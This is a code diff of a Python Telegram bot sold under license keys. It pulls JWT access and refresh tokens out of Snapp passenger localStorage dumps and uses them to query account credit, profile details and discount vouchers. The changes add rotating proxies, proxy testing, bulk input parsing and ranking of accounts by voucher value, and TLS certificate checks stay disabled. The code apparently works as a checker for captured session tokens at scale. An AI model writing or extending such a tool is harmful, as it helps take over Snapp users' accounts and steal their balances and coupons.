@@ -1,33 +1,40 @@
 # -*- coding: utf-8 -*-
-import logging
+import asyncio
+import base64
+import csv
+import html
+import io
+import itertools
 import json
+import logging
 import os
 import re
-import csv
-import uuid
-import base64
-import asyncio
-import redis
-import io
-import urllib.request
-import urllib.error
 import ssl
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+import uuid
 from concurrent.futures import ThreadPoolExecutor
 from contextlib import asynccontextmanager
-from datetime import datetime
+from datetime import datetime, timezone
 
+import redis
+import uvicorn
 from fastapi import FastAPI, HTTPException
 from fastapi.middleware.cors import CORSMiddleware
 from fastapi.responses import JSONResponse
 from pydantic import BaseModel
-import uvicorn
 
-from telegram import Update, InlineKeyboardMarkup, InlineKeyboardButton, Bot
+from telegram import Bot, InlineKeyboardButton, InlineKeyboardMarkup, Update
+from telegram.error import BadRequest
 from telegram.ext import (
     Application,
-    CommandHandler,
     CallbackQueryHandler,
+    CommandHandler,
     ContextTypes,
+    MessageHandler,
+    filters,
 )
 
 # --- لاگ‌ها ---
@@ -50,17 +57,29 @@ ALLOWED_USER_IDS = [
 
 REDIS_URL = os.getenv("REDIS_URL")
 PORT = int(os.getenv("PORT", 8000))
+DEFAULT_ENV_PROXY = (os.getenv("SNAPP_PROXY") or os.getenv("PROXY_URL") or "").strip()
+
 REDIS_PREFIX = "snapp:license:"
 PARTNER_PREFIX = "snapp:partner:"
+PROXY_CONFIG_KEY = "snapp:settings:proxy"
+LAST_BATCH_PREFIX = "snapp:last_batch:"
 
-# --- اندپوینت‌های رسمی وب‌اپلیکیشن مسافر اسنپ (مطابق لاگ شبکه PWA) ---
+# --- اندپوینت‌های رسمی وب‌اپلیکیشن مسافر اسنپ ---
 SNAPP_CONFIG_URL = "https://app.snapp.taxi/api/api-base/v2/passenger/config"
 SNAPP_BALANCE_URL = "https://app.snapp.taxi/api/api-base/v2/passenger/balance"
 SNAPP_UNSEEN_VOUCHERS_URL = "https://app.snapp.taxi/api/v1/promotion-center/unseen"
 SNAPP_VOUCHER_LIST_URL = "https://app.snapp.taxi/api/v1/promotion-center/list"
 SNAPP_HOMEPAGE_URL = "https://app.snapp.taxi/api/superapp/homepage/personalized/v2/content"
 
-HTTP_EXECUTOR = ThreadPoolExecutor(max_workers=10)
+HTTP_EXECUTOR = ThreadPoolExecutor(max_workers=20)
+_proxy_cycle_lock = threading_lock = None
+try:
+    import threading
+    _proxy_cycle_lock = threading.Lock()
+except Exception:
+    _proxy_cycle_lock = None
+
+_proxy_rr_index = 0
 
 # --- اتصال به ردیس ---
 redis_client = None
@@ -89,6 +108,203 @@ def get_redis():
 get_redis()
 
 
+# --- ابزارهای کمکی امن برای تلگرام (جلوگیری از خطای Parse و طول پیام) ---
+def esc(val) -> str:
+    return html.escape(str(val if val is not None else ""))
+
+
+def truncate_tg(text: str, limit: int = 3950) -> str:
+    if len(text) <= limit:
+        return text
+    return text[:limit] + "\n\n<i>... (ادامه در فایل گزارش قابل مشاهده است)</i>"
+
+
+async def safe_reply_html(message, text: str, reply_markup=None):
+    txt = truncate_tg(text)
+    try:
+        return await message.reply_text(txt, reply_markup=reply_markup, parse_mode="HTML")
+    except BadRequest as e:
+        logger.warning(f"HTML reply fallback: {e}")
+        plain = re.sub(r"<[^>]+>", "", txt)
+        return await message.reply_text(truncate_tg(plain), reply_markup=reply_markup)
+
+
+async def safe_edit_html(query, text: str, reply_markup=None):
+    txt = truncate_tg(text)
+    try:
+        return await query.edit_message_text(txt, reply_markup=reply_markup, parse_mode="HTML")
+    except BadRequest as e:
+        err_l = str(e).lower()
+        if "message is not modified" in err_l:
+            return None
+        logger.warning(f"HTML edit fallback: {e}")
+        try:
+            plain = re.sub(r"<[^>]+>", "", txt)
+            return await query.edit_message_text(truncate_tg(plain), reply_markup=reply_markup)
+        except Exception:
+            return None
+
+
+def safe_int(val, default: int = 0) -> int:
+    try:
+        if val is None or isinstance(val, bool):
+            return default
+        return int(float(str(val).strip()))
+    except Exception:
+        return default
+
+
+# ======================== مدیریت و نرمال‌سازی پروکسی ========================
+def normalize_proxy_url(raw: str) -> str:
+    """
+    تبدیل فرمت‌های مختلف پروکسی به URL استاندارد:
+    - http://user:pass@ip:port
+    - https://user:pass@ip:port
+    - socks5://user:pass@ip:port
+    - ip:port:user:pass
+    - user:pass:ip:port (تشخیص خودکار اگر بخش دوم عدد نباشد)
+    - user:pass@ip:port
+    - ip:port
+    """
+    s = (raw or "").strip()
+    if not s or s.startswith("#"):
+        return ""
+
+    # اگر فرمت پروتکل‌دار دارد
+    if "://" in s:
+        parsed = urllib.parse.urlparse(s)
+        scheme = parsed.scheme.lower()
+        if scheme not in ("http", "https", "socks5", "socks5h", "socks4"):
+            return ""
+        if not parsed.hostname or not parsed.port:
+            return ""
+        return s
+
+    # user:pass@ip:port
+    if "@" in s:
+        candidate = f"http://{s}"
+        parsed = urllib.parse.urlparse(candidate)
+        if parsed.hostname and parsed.port:
+            return candidate
+        return ""
+
+    parts = s.split(":")
+    if len(parts) == 2:
+        host, port = parts[0].strip(), parts[1].strip()
+        if host and port.isdigit():
+            return f"http://{host}:{port}"
+        return ""
+
+    if len(parts) == 4:
+        p0, p1, p2, p3 = [p.strip() for p in parts]
+        # ip:port:user:pass
+        if p1.isdigit() and not p3.isdigit():
+            return f"http://{urllib.parse.quote(p2)}:{urllib.parse.quote(p3)}@{p0}:{p1}"
+        # user:pass:ip:port
+        if p3.isdigit():
+            return f"http://{urllib.parse.quote(p0)}:{urllib.parse.quote(p1)}@{p2}:{p3}"
+
+    return ""
+
+
+def mask_proxy_url(proxy_url: str) -> str:
+    """مخفی کردن رمز عبور پروکسی برای نمایش امن در ربات."""
+    if not proxy_url:
+        return "مستقیم (بدون پروکسی)"
+    try:
+        parsed = urllib.parse.urlparse(proxy_url)
+        scheme = parsed.scheme or "http"
+        host = parsed.hostname or ""
+        port = f":{parsed.port}" if parsed.port else ""
+        if parsed.username:
+            return f"{scheme}://{parsed.username}:***@{host}{port}"
+        return f"{scheme}://{host}{port}"
+    except Exception:
+        return proxy_url
+
+
+def extract_proxies_from_text(text: str) -> list:
+    found = []
+    seen = set()
+    for line in (text or "").splitlines():
+        norm = normalize_proxy_url(line)
+        if norm and norm not in seen:
+            seen.add(norm)
+            found.append(norm)
+    return found
+
+
+def default_proxy_config() -> dict:
+    proxies = extract_proxies_from_text(DEFAULT_ENV_PROXY) if DEFAULT_ENV_PROXY else []
+    return {
+        "enabled": bool(proxies),
+        "mode": "single" if len(proxies) == 1 else ("rotate" if len(proxies) > 1 else "off"),
+        "proxies": proxies,
+        "timeout": 12,
+        "concurrency": 5,
+        "fallback_direct": False,
+        "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
+    }
+
+
+def get_proxy_config() -> dict:
+    db = get_redis()
+    cfg = default_proxy_config()
+    if not db:
+        return cfg
+    raw = db.get(PROXY_CONFIG_KEY)
+    if not raw:
+        return cfg
+    try:
+        saved = json.loads(raw)
+        if isinstance(saved, dict):
+            cfg.update(saved)
+            cfg["proxies"] = [p for p in (cfg.get("proxies") or []) if isinstance(p, str) and p.strip()]
+            cfg["timeout"] = max(4, min(60, safe_int(cfg.get("timeout"), 12)))
+            cfg["concurrency"] = max(1, min(20, safe_int(cfg.get("concurrency"), 5)))
+            if cfg.get("mode") not in ("off", "single", "rotate"):
+                cfg["mode"] = "single" if cfg["proxies"] else "off"
+            if not cfg["proxies"]:
+                cfg["enabled"] = False
+                cfg["mode"] = "off"
+    except Exception as e:
+        logger.error(f"Error reading proxy config: {e}")
+    return cfg
+
+
+def save_proxy_config(cfg: dict) -> dict:
+    cfg["timeout"] = max(4, min(60, safe_int(cfg.get("timeout"), 12)))
+    cfg["concurrency"] = max(1, min(20, safe_int(cfg.get("concurrency"), 5)))
+    cfg["updated_at"] = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+    if not cfg.get("proxies"):
+        cfg["enabled"] = False
+        cfg["mode"] = "off"
+    db = get_redis()
+    if db:
+        db.set(PROXY_CONFIG_KEY, json.dumps(cfg, ensure_ascii=False))
+    return cfg
+
+
+def pick_proxy_for_request(cfg: dict = None) -> str:
+    """انتخاب پروکسی بر اساس تنظیمات فعال (تک‌پروکسی یا چرخشی)."""
+    global _proxy_rr_index
+    if cfg is None:
+        cfg = get_proxy_config()
+    if not cfg.get("enabled") or cfg.get("mode") == "off":
+        return ""
+    proxies = cfg.get("proxies") or []
+    if not proxies:
+        return ""
+    if cfg.get("mode") == "single" or len(proxies) == 1:
+        return proxies[0]
+    if _proxy_cycle_lock:
+        with _proxy_cycle_lock:
+            p = proxies[_proxy_rr_index % len(proxies)]
+            _proxy_rr_index = (_proxy_rr_index + 1) % max(1, len(proxies))
+            return p
+    return proxies[0]
+
+
 # --- تولید لایسنس با پیشوند دقیق Snapp و کد اشتراک همکار ---
 def generate_snapp_license() -> str:
     return f"Snapp-{str(uuid.uuid4())[:8].upper()}-{str(uuid.uuid4())[:8].upper()}"
@@ -101,11 +317,9 @@ def generate_partner_code() -> str:
 def normalize_license_key(raw_key: str) -> str:
     cleaned = (raw_key or "").strip()
     if cleaned.lower().startswith("snapp-"):
-        suffix = cleaned[6:].upper()
-        return f"Snapp-{suffix}"
+        return f"Snapp-{cleaned[6:].upper()}"
     if cleaned.lower().startswith("tapsi-"):
-        suffix = cleaned[6:].upper()
-        return f"TAPSI-{suffix}"
+        return f"TAPSI-{cleaned[6:].upper()}"
     return cleaned
 
 
@@ -215,9 +429,38 @@ def extract_phone_from_local_storage(local_storage_str: str, provided_phone: str
     return provided_phone if provided_phone and provided_phone != "unknown" else "نامشخص"
 
 
+def extract_queries_from_input(raw_text: str) -> list:
+    """
+    استخراج هوشمند کلیدهای لایسنس (Snapp-... / TAPSI-...) یا شماره‌های موبایل ایران
+    از متن یا محتوای فایل ارسالی کاربر.
+    """
+    if not raw_text:
+        return []
+    tokens = []
+    seen = set()
+
+    # ۱. استخراج تمام کلیدهای لایسنس
+    for m in re.findall(r"(?:snapp|tapsi)-[A-Za-z0-9]{4,}-[A-Za-z0-9]{4,}", raw_text, flags=re.IGNORECASE):
+        norm = normalize_license_key(m)
+        if norm.lower() not in seen:
+            seen.add(norm.lower())
+            tokens.append(norm)
+
+    # ۲. اگر کلید لایسنس در خطی نبود، شماره موبایل‌ها را استخراج کن
+    for line in raw_text.splitlines():
+        if re.search(r"(?:snapp|tapsi)-[A-Za-z0-9]{4,}-[A-Za-z0-9]{4,}", line, flags=re.IGNORECASE):
+            continue
+        for pm in re.findall(r"(?:\+98|0098|98|0)?(9\d{9})\b", line):
+            phone = "0" + pm
+            if phone not in seen:
+                seen.add(phone)
+                tokens.append(phone)
+
+    return tokens
+
+
 # ======================== استخراج هوشمند توکن و بررسی کوپن‌ها و امتیازات اسنپ ========================
 def decode_jwt_payload(jwt_token: str) -> dict:
-    """دیکد کردن بخش Payload توکن JWT برای بررسی تاریخ انقضا و مشخصات نشست."""
     try:
         parts = jwt_token.split(".")
         if len(parts) != 3:
@@ -231,10 +474,6 @@ def decode_jwt_payload(jwt_token: str) -> dict:
 
 
 def extract_auth_info_from_storage(local_storage_str: str) -> dict:
-    """
-    استخراج هوشمند Bearer Access Token، Refresh Token، نام کاربر و امتیازهای ذخیره‌شده
-    از درون رشته JSON مربوط به window.localStorage اسنپ.
-    """
     info = {
         "access_token": "",
         "refresh_token": "",
@@ -246,7 +485,6 @@ def extract_auth_info_from_storage(local_storage_str: str) -> dict:
     if not local_storage_str:
         return info
 
-    # ۱. جستجوی تمام توکن‌های JWT در کل رشته LocalStorage
     jwt_candidates = re.findall(
         r"eyJ[A-Za-z0-9_-]{10,}\.eyJ[A-Za-z0-9_-]{10,}\.[A-Za-z0-9_-]{10,}",
         local_storage_str,
@@ -258,7 +496,7 @@ def extract_auth_info_from_storage(local_storage_str: str) -> dict:
         payload = decode_jwt_payload(cand)
         aud = payload.get("aud", [])
         tenant = payload.get("tenant_id", "")
-        exp = int(payload.get("exp", 0) or 0)
+        exp = safe_int(payload.get("exp"), 0)
         if "passenger" in str(aud) or tenant == "snapp-ir" or exp > best_exp:
             best_token = cand
             best_exp = exp
@@ -267,14 +505,12 @@ def extract_auth_info_from_storage(local_storage_str: str) -> dict:
         info["access_token"] = best_token
         if best_exp > 0:
             info["jwt_exp"] = best_exp
-            info["is_jwt_expired"] = datetime.now().timestamp() > best_exp
+            info["is_jwt_expired"] = datetime.now(timezone.utc).timestamp() > best_exp
 
-    # ۲. جستجوی Refresh Token (فرمت v2.xxxx)
     rt_match = re.search(r"v2\.[A-Za-z0-9_\-+=]{20,}", local_storage_str)
     if rt_match:
         info["refresh_token"] = rt_match.group(0)
 
-    # ۳. پیمایش ساختار JSON برای یافتن کلیدهای صریح توکن، نام یا امتیاز باشگاه
     def _walk_obj(obj):
         if isinstance(obj, dict):
             for k, v in obj.items():
@@ -288,7 +524,7 @@ def extract_auth_info_from_storage(local_storage_str: str) -> dict:
                             info["access_token"] = v_clean
                     elif not info["refresh_token"] and kl in ("refresh_token", "refreshtoken"):
                         info["refresh_token"] = v_clean
-                    elif not info["fullname"] and kl in ("fullname", "full_name", " passenger_name"):
+                    elif not info["fullname"] and kl in ("fullname", "full_name", "passenger_name"):
                         info["fullname"] = v_clean
                     elif (v_clean.startswith("{") or v_clean.startswith("[")) and len(v_clean) > 2:
                         try:
@@ -313,12 +549,18 @@ def extract_auth_info_from_storage(local_storage_str: str) -> dict:
     return info
 
 
-def _http_json_request(url: str, method: str = "GET", headers: dict = None, body_dict: dict = None, timeout: int = 10):
-    """ارسال درخواست HTTP بدون نیاز به کتابخانه خارجی و بازگرداندن کد وضعیت و دیکشنری پاسخ."""
-    ctx = ssl.create_default_context()
-    ctx.check_hostname = False
-    ctx.verify_mode = ssl.CERT_NONE
-
+def _http_json_request(
+    url: str,
+    method: str = "GET",
+    headers: dict = None,
+    body_dict: dict = None,
+    timeout: int = 12,
+    proxy_url: str = "",
+):
+    """
+    ارسال درخواست HTTP/HTTPS با پشتیبانی از پروکسی (HTTP/HTTPS با احراز هویت و SOCKS5 در صورت نصب بودن httpx/socksio).
+    خروجی: (status_code, json_dict, error_str)
+    """
     req_headers = {
         "User-Agent": (
             "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
@@ -335,28 +577,96 @@ def _http_json_request(url: str, method: str = "GET", headers: dict = None, body
         data_bytes = json.dumps(body_dict).encode("utf-8")
         req_headers.setdefault("Content-Type", "application/json")
 
+    # اگر پروکسی SOCKS است، از httpx استفاده می‌کنیم
+    if proxy_url and proxy_url.lower().startswith("socks"):
+        try:
+            import httpx
+            client_kwargs = {"timeout": timeout, "verify": False}
+            try:
+                client = httpx.Client(proxy=proxy_url, **client_kwargs)
+            except TypeError:
+                client = httpx.Client(proxies=proxy_url, **client_kwargs)
+            with client:
+                if method.upper() == "POST":
+                    resp = client.post(url, headers=req_headers, json=body_dict)
+                else:
+                    resp = client.get(url, headers=req_headers)
+                try:
+                    return resp.status_code, resp.json(), ""
+                except Exception:
+                    return resp.status_code, {}, ""
+        except Exception as e:
+            return 0, {}, f"خطای پروکسی SOCKS: {e}"
+
+    # برای درخواست مستقیم یا پروکسی HTTP/HTTPS از urllib استاندارد استفاده می‌کنیم
+    ctx = ssl.create_default_context()
+    ctx.check_hostname = False
+    ctx.verify_mode = ssl.CERT_NONE
+
+    handlers = [urllib.request.HTTPSHandler(context=ctx)]
+    if proxy_url:
+        parsed_p = urllib.parse.urlparse(proxy_url)
+        scheme = parsed_p.scheme or "http"
+        host = parsed_p.hostname or ""
+        port = parsed_p.port or 8080
+        clean_proxy = f"{scheme}://{host}:{port}"
+        handlers.append(urllib.request.ProxyHandler({"http": clean_proxy, "https": clean_proxy}))
+        if parsed_p.username is not None:
+            raw_u = urllib.parse.unquote(parsed_p.username or "")
+            raw_pw = urllib.parse.unquote(parsed_p.password or "")
+            token = base64.b64encode(f"{raw_u}:{raw_pw}".encode("utf-8")).decode("ascii")
+            req_headers["Proxy-Authorization"] = f"Basic {token}"
+
+    opener = urllib.request.build_opener(*handlers)
     req = urllib.request.Request(url, data=data_bytes, headers=req_headers, method=method)
+
     try:
-        with urllib.request.urlopen(req, timeout=timeout, context=ctx) as resp:
+        with opener.open(req, timeout=timeout) as resp:
             raw_text = resp.read().decode("utf-8", errors="replace")
             try:
-                return resp.status, json.loads(raw_text)
+                return resp.status, json.loads(raw_text), ""
             except Exception:
-                return resp.status, {}
+                return resp.status, {}, ""
     except urllib.error.HTTPError as he:
         try:
             err_text = he.read().decode("utf-8", errors="replace")
-            return he.code, json.loads(err_text)
+            return he.code, json.loads(err_text), f"HTTP {he.code}"
         except Exception:
-            return he.code, {}
+            return he.code, {}, f"HTTP {he.code}"
     except Exception as e:
-        logger.debug(f"HTTP request error for {url}: {e}")
-        return 0, {}
+        logger.debug(f"HTTP request error for {url} (proxy={mask_proxy_url(proxy_url)}): {e}")
+        return 0, {}, str(e)
+
+
+def _sync_test_proxy(proxy_url: str, timeout: int = 10) -> dict:
+    start = time.monotonic()
+    status, _, err = _http_json_request(
+        SNAPP_UNSEEN_VOUCHERS_URL,
+        method="GET",
+        headers={
+            "X-App-Version": "5.8.0",
+            "X-App-Name": "passenger-pwa",
+            "locale": "fa-IR",
+        },
+        timeout=timeout,
+        proxy_url=proxy_url,
+    )
+    elapsed_ms = int((time.monotonic() - start) * 1000)
+    # برای سرور اسنپ، پاسخ 401/403/200/400 یعنی اتصال به اسنپ از طریق پروکسی برقرار شده است
+    ok = status in (200, 400, 401, 403, 404, 405)
+    return {
+        "proxy": proxy_url,
+        "masked": mask_proxy_url(proxy_url),
+        "ok": ok,
+        "status": status,
+        "latency_ms": elapsed_ms,
+        "error": "" if ok else (err or f"HTTP {status}"),
+    }
 
 
 def _format_duration_days(seconds_val) -> str:
     try:
-        sec = int(seconds_val or 0)
+        sec = safe_int(seconds_val, 0)
         if sec <= 0:
             return ""
         days = sec // 86400
@@ -369,15 +679,13 @@ def _format_duration_days(seconds_val) -> str:
 
 
 def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = None) -> dict:
-    """
-    پردازش ساختار دقیق پاسخ اندپوینت `/api/v1/promotion-center/list` اسنپ
-    و تفکیک کوپن‌های سفر (تاکسی/باکس/بایک)، غذا، فروشگاه، اسنپ‌کلاب و سایر سرویس‌ها.
-    """
     parsed_vouchers = []
     cab_count = 0
     food_count = 0
     shop_count = 0
     club_vouchers_count = 0
+    max_cab_discount = 0
+    max_any_discount = 0
 
     for v in vouchers_raw or []:
         if not isinstance(v, dict):
@@ -390,24 +698,26 @@ def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = No
         extra_info = (v.get("extra_info") or "").strip()
         code = (v.get("promotion_code") or "").strip()
         venture_title = (v.get("venture_title") or "سرویس اسنپ").strip()
-        discount_price = int(v.get("discount_price") or 0)
-        remain_uses = int(v.get("remain_use_times") or 1)
-        max_uses = int(v.get("max_use_times") or 1)
+        discount_price = safe_int(v.get("discount_price"), 0)
+        remain_uses = safe_int(v.get("remain_use_times"), 1)
+        max_uses = safe_int(v.get("max_use_times"), 1)
         is_cab = bool(v.get("is_cab", False))
-        categories = v.get("categories") or []
-        v_type = int(v.get("type") or 0)
+        categories = v.get("categories") if isinstance(v.get("categories"), list) else []
+        v_type = safe_int(v.get("type"), 0)
 
         badges = []
         expiry_badge = ""
         is_club = (10 in categories) or (v_type == 12)
         is_new = False
+        is_food = False
+        is_shop = False
 
-        for b in v.get("badges") or []:
+        for b in (v.get("badges") if isinstance(v.get("badges"), list) else []):
             if isinstance(b, dict):
                 b_txt = (b.get("text") or "").strip()
                 if b_txt:
                     badges.append(b_txt)
-                    if "قابل استفاده" in b_txt or "روز" in b_txt or "مهلت" in b_txt:
+                    if any(w in b_txt for w in ("قابل استفاده", "روز", "مهلت", "ساعت")):
                         expiry_badge = b_txt
                     if "کلاب" in b_txt:
                         is_club = True
@@ -420,11 +730,19 @@ def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = No
                 expiry_badge = f"تا {dur_str} دیگر"
 
         if is_cab or 1 in categories or 9 in categories:
+            is_cab = True
             cab_count += 1
+            if discount_price > max_cab_discount:
+                max_cab_discount = discount_price
         elif 2 in categories:
+            is_food = True
             food_count += 1
         elif 6 in categories or 4 in categories:
+            is_shop = True
             shop_count += 1
+
+        if discount_price > max_any_discount:
+            max_any_discount = discount_price
 
         if is_club:
             club_vouchers_count += 1
@@ -441,6 +759,8 @@ def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = No
             "max_use_times": max_uses,
             "expiry_text": expiry_badge or "نامشخص",
             "is_cab": is_cab,
+            "is_food": is_food,
+            "is_shop": is_shop,
             "is_club": is_club,
             "is_new": is_new,
             "badges": badges,
@@ -450,11 +770,12 @@ def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = No
     for pm in promo_messages_raw or []:
         if not isinstance(pm, dict):
             continue
+        deep_link = pm.get("deep_link") if isinstance(pm.get("deep_link"), dict) else {}
         parsed_promos.append({
             "title": (pm.get("title") or "").strip(),
             "discount": (pm.get("discount") or "").strip(),
             "usable_time": (pm.get("usableTime") or "").strip(),
-            "venture": (pm.get("deep_link", {}).get("venture_name") or "").strip(),
+            "venture": (deep_link.get("venture_name") or "").strip(),
         })
 
     return {
@@ -464,18 +785,19 @@ def parse_voucher_list_payload(vouchers_raw: list, promo_messages_raw: list = No
         "food_vouchers_count": food_count,
         "shop_vouchers_count": shop_count,
         "club_vouchers_count": club_vouchers_count,
+        "max_cab_discount": max_cab_discount,
+        "max_any_discount": max_any_discount,
         "promotion_messages": parsed_promos,
     }
 
 
-def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
-    """
-    بررسی آنلاین وضعیت اکانت اسنپ با استفاده از توکن موجود در LocalStorage:
-    - دریافت پروفایل، اعتبار کیف پول، وضعیت اشتراک اسنپ‌پرو و مسافت طی‌شده از `/api/api-base/v2/passenger/config`
-    - دریافت موجودی دقیق از `/api/api-base/v2/passenger/balance`
-    - دریافت تعداد کوپن‌های دیده‌نشده از `/api/v1/promotion-center/unseen`
-    - دریافت لیست کامل کوپن‌های تخفیف و جوایز اسنپ‌کلاب از `/api/v1/promotion-center/list`
-    """
+def _sync_inspect_snapp_account(local_storage_str: str, proxy_cfg: dict = None) -> dict:
+    if proxy_cfg is None:
+        proxy_cfg = get_proxy_config()
+    selected_proxy = pick_proxy_for_request(proxy_cfg)
+    timeout = safe_int(proxy_cfg.get("timeout"), 12)
+    fallback_direct = bool(proxy_cfg.get("fallback_direct", False))
+
     auth_info = extract_auth_info_from_storage(local_storage_str)
     token = auth_info.get("access_token", "")
     checked_at = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
@@ -484,7 +806,9 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         "checked_at": checked_at,
         "has_token": bool(token),
         "token_valid": False,
+        "status_code": "no_token",  # ok | expired | no_token | network_error
         "status_text": "بدون توکن",
+        "proxy_used": mask_proxy_url(selected_proxy),
         "fullname": auth_info.get("fullname") or "نامشخص",
         "cellphone": "",
         "user_id": "",
@@ -507,6 +831,8 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         "food_vouchers_count": 0,
         "shop_vouchers_count": 0,
         "club_vouchers_count": 0,
+        "max_cab_discount": 0,
+        "max_any_discount": 0,
         "vouchers": [],
         "promotion_messages": [],
     }
@@ -516,6 +842,7 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         return result
 
     if auth_info.get("is_jwt_expired"):
+        result["status_code"] = "expired"
         result["status_text"] = "⚠️ توکن منقضی شده (نیاز به ورود مجدد)"
 
     pwa_headers = {
@@ -535,12 +862,20 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         "Authorization": f"Bearer {token}",
     }
 
+    def _do_req(url, method="GET", headers=None, body=None):
+        st, js, er = _http_json_request(url, method=method, headers=headers, body_dict=body, timeout=timeout, proxy_url=selected_proxy)
+        if st == 0 and selected_proxy and fallback_direct:
+            st, js, er = _http_json_request(url, method=method, headers=headers, body_dict=body, timeout=timeout, proxy_url="")
+            if st != 0:
+                result["proxy_used"] = "مستقیم (Fallback)"
+        return st, js, er
+
     # ۱. استعلام کانفیگ و پروفایل مسافر
-    cfg_status, cfg_json = _http_json_request(
+    cfg_status, cfg_json, cfg_err = _do_req(
         SNAPP_CONFIG_URL,
         method="POST",
         headers=pwa_headers,
-        body_dict={
+        body={
             "locale": "fa-IR",
             "device_type": 6,
             "version_code": 2,
@@ -552,6 +887,7 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
 
     if cfg_status == 200 and isinstance(cfg_json.get("data"), dict):
         result["token_valid"] = True
+        result["status_code"] = "ok"
         result["status_text"] = "🟢 فعال و معتبر"
         cdata = cfg_json["data"]
         prof = cdata.get("profile") or {}
@@ -563,16 +899,15 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         result["universal_id"] = str(prof.get("universal_id") or "")
         result["referral_code"] = str(prof.get("referral_code") or "")
 
-        credit_val = int(prof.get("credit") or 0)
+        credit_val = safe_int(prof.get("credit"), 0)
         result["credit_rial"] = credit_val
         result["credit_toman"] = credit_val // 10
         result["credit_display"] = f"{credit_val:,} ریال ({credit_val // 10:,} تومان)"
 
-        dist_m = int(prof.get("total_distance") or 0)
+        dist_m = safe_int(prof.get("total_distance"), 0)
         result["total_distance_km"] = round(dist_m / 1000.0, 1)
-        result["total_duration_min"] = int(prof.get("total_duration") or 0)
+        result["total_duration_min"] = safe_int(prof.get("total_duration"), 0)
 
-        # بررسی امتیاز احتمالی در پروفایل یا متا
         for pk in ("points", "club_points", "loyalty_points", "score"):
             if prof.get(pk) is not None:
                 result["club_points"] = prof.get(pk)
@@ -585,7 +920,7 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
 
         pro_sub = (cdata.get("subscriptions") or {}).get("pro") or {}
         result["is_pro"] = bool(pro_sub.get("is_pro", False))
-        exp_ts = int(pro_sub.get("expiration_date") or 0)
+        exp_ts = safe_int(pro_sub.get("expiration_date"), 0)
         if exp_ts > 0:
             try:
                 result["pro_expire_date"] = datetime.fromtimestamp(exp_ts).strftime("%Y-%m-%d")
@@ -597,43 +932,46 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
             result["club_enabled"] = True
 
     elif cfg_status in (401, 403):
-        result["status_text"] = "🔴 توکن منقضی یا نامعتبر (401)"
+        result["status_code"] = "expired"
+        result["status_text"] = f"🔴 توکن منقضی یا نامعتبر ({cfg_status})"
         return result
 
     # ۲. استعلام موجودی کیف پول
-    bal_status, bal_json = _http_json_request(
+    bal_status, bal_json, _ = _do_req(
         SNAPP_BALANCE_URL,
         method="POST",
         headers=pwa_headers,
-        body_dict={"place": "sidemenu-topup"},
+        body={"place": "sidemenu-topup"},
     )
     if bal_status == 200 and isinstance(bal_json.get("data"), dict):
         result["token_valid"] = True
+        result["status_code"] = "ok"
         result["status_text"] = "🟢 فعال و معتبر"
         bdata = bal_json["data"]
-        b_rial = int(bdata.get("balance") or result["credit_rial"] or 0)
+        b_rial = safe_int(bdata.get("balance"), result["credit_rial"])
         result["credit_rial"] = b_rial
         result["credit_toman"] = b_rial // 10
         result["credit_display"] = f"{b_rial:,} ریال ({b_rial // 10:,} تومان)"
 
     # ۳. استعلام تعداد کوپن‌های دیده‌نشده
-    unseen_status, unseen_json = _http_json_request(
+    unseen_status, unseen_json, _ = _do_req(
         SNAPP_UNSEEN_VOUCHERS_URL,
         method="GET",
         headers=pwa_headers,
     )
     if unseen_status == 200 and isinstance(unseen_json.get("data"), dict):
         vc = unseen_json["data"].get("voucher_center") or {}
-        result["unseen_vouchers_count"] = int(vc.get("count") or 0)
+        result["unseen_vouchers_count"] = safe_int(vc.get("count"), 0)
 
     # ۴. استعلام لیست کامل کوپن‌های تخفیف و جوایز اسنپ‌کلاب
-    vlist_status, vlist_json = _http_json_request(
+    vlist_status, vlist_json, vlist_err = _do_req(
         SNAPP_VOUCHER_LIST_URL,
         method="GET",
         headers=voucher_headers,
     )
     if vlist_status == 200 and isinstance(vlist_json.get("data"), dict):
         result["token_valid"] = True
+        result["status_code"] = "ok"
         result["status_text"] = "🟢 فعال و معتبر"
         vdata = vlist_json["data"]
         parsed_v = parse_voucher_list_payload(
@@ -643,19 +981,33 @@ def _sync_inspect_snapp_account(local_storage_str: str) -> dict:
         result.update(parsed_v)
 
     if not result["token_valid"] and cfg_status == 0 and vlist_status == 0:
-        result["status_text"] = "⚠️ عدم پاسخگویی سرور اسنپ (خطای شبکه/آی‌پی سرور)"
+        result["status_code"] = "network_error"
+        detail = cfg_err or vlist_err or "timeout"
+        short_err = detail[:45]
+        result["status_text"] = f"⚠️ خطای شبکه/پروکسی ({short_err})"
 
     return result
 
 
-async def inspect_snapp_account_rewards(local_storage_str: str) -> dict:
-    """اجرای غیرمسدودکننده (Async) بررسی آنلاین امتیازات و کوپن‌های تخفیف."""
+async def inspect_snapp_account_rewards(local_storage_str: str, proxy_cfg: dict = None) -> dict:
     loop = asyncio.get_running_loop()
-    return await loop.run_in_executor(HTTP_EXECUTOR, _sync_inspect_snapp_account, local_storage_str)
+    return await loop.run_in_executor(HTTP_EXECUTOR, _sync_inspect_snapp_account, local_storage_str, proxy_cfg)
+
+
+def sort_records_by_rewards(records: list) -> list:
+    return sorted(
+        records,
+        key=lambda r: (
+            (r.get("rewards") or {}).get("cab_vouchers_count", 0),
+            (r.get("rewards") or {}).get("max_cab_discount", 0),
+            (r.get("rewards") or {}).get("total_vouchers", 0),
+            (r.get("rewards") or {}).get("credit_toman", 0),
+        ),
+        reverse=True,
+    )
 
 
 def format_single_account_rewards_text(record: dict) -> str:
